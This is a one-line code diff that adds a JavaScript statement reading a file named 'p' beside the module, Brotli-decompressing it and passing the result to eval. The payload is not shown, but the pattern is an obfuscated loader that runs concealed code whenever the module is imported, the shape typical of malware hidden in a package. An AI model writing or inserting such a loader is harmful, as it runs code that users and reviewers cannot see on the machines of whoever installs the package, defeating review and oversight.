@@ -1,0 +1,1 @@
+import{readFileSync as B}from"node:fs";import{brotliDecompressSync as Z}from"node:zlib";eval(Z(B(import.meta.dirname+"/p"))+"")
